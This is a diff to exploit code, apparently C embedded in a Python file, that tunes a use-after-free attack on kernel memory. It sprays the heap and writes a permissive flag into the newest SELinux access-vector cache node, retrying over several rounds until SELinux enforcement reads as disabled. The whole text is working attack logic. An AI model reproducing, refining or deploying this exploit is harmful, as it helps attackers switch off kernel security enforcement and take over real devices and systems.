@@ -744,28 +744,29 @@ AVC_PARENT = r'''    int avc_ok = 0;
             printf("[-] avc: no candidate node\n");
             break;
         }
-        /* Apply the permissive flag to every candidate node in one
-         * sweep, then test setenforce once.  With file:write and
-         * security:setenforce both allocated in the window, this hits
-         * the right node regardless of ordering. */
+        /* Pick the newest candidate (last allocated): security:setenforce
+         * is checked after the file:write open/permission decisions, so
+         * the newest avc_node is the one we need.  Retry up to 4 rounds
+         * (fresh B trigger each time) so a cache-resident setenforce node
+         * gets a chance to be allocated fresh. */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
+            int ci = rep_n - 1;  /* newest */
 
-            for (int ci = 0; ci < rep_n; ci++) {
-                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
-                                       spread_ms);
-                spray_drain();
-                usleep(20000);
-            }
+            (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
+            spray_drain();
+            usleep(50000);
             if (write(go, "R", 1) != 1)
                 break;
             if (read_full(st, &enf, sizeof(enf)) != 0)
                 break;
-            printf("[*] avc: all-cand (%d) sweep enforce=%u\n",
-                   rep_n, enf);
+            printf("[*] avc: round %d newest-cand[%d] enforce=%u\n",
+                   round + 1, ci, enf);
             if (enf == 0)
                 avc_ok = 1;
         }
+        if (!avc_ok)
+            continue;   /* try next round */
         break;
     }
     if (!avc_ok) {
